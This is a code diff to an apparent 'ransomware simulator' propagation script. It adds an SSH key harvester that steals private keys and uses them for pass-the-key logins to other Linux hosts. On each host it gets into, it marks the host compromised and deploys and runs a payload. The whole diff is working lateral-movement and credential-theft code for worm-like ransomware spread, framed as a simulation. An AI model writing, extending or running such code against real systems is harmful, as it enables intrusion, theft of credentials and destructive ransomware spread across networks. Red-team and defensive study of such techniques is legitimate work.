@@ -6,6 +6,7 @@ from ransomware_simulator import RansomwareSimulator
 from nmap_scanner import NmapScanner
 from wmi_exec import WmiExec
 from ssh_exec import SshExec
+from ssh_key_harvester import SshKeyHarvester
 import json
 
 def get_credentials(config_file="simulation_credentials.json"):
@@ -82,16 +83,32 @@ def propagate(start_path, initial_host, webdav_url=None):
                     print(f"[-] Failed to connect to Windows host {host} with user {cred['username']}: {e}")
 
         elif scan_results['scan'][host].get('tcp', {}).get(22, {}).get('state') == 'open':
-            # Assume Linux
-            for cred in credentials:
-                try:
-                    with SshExec(host, cred['username'], cred['password']) as executor:
-                        print(f"[+] Successfully authenticated to Linux host {host} as {cred['username']}")
-                        compromised_hosts.add(host)
-                        deploy_and_execute_on_linux(executor, host, webdav_url)
-                        break # Move to the next host
-                except Exception as e:
-                    print(f"[-] Failed to connect to Linux host {host} with user {cred['username']}: {e}")
+            # Assume Linux - Use Key Harvester
+            print("[+] Harvesting SSH keys and targets for advanced lateral movement...")
+            harvester = SshKeyHarvester()
+            ssh_targets = harvester.harvest()
+
+            for target_host, info in ssh_targets.items():
+                if target_host in compromised_hosts:
+                    continue
+
+                for key_file in info['keys']:
+                    for user in info['users']:
+                        try:
+                            print(f"[*] Attempting Pass-the-Key to {user}@{target_host} with key {key_file}")
+                            with SshExec(target_host, user, key_filename=key_file) as executor:
+                                # Check for a successful connection by running a simple command
+                                stdout, stderr = executor.execute("whoami")
+                                if stdout.strip() == user:
+                                    print(f"[+] Successfully authenticated to {user}@{target_host}")
+                                    compromised_hosts.add(target_host)
+                                    deploy_and_execute_on_linux(executor, target_host, webdav_url)
+                                    break  # Move to the next key
+                        except Exception as e:
+                            print(f"[-] Failed to connect to {user}@{target_host}: {e}")
+                    else:
+                        continue
+                    break
 
 def deploy_and_execute_on_windows(executor, host, webdav_url):
     """
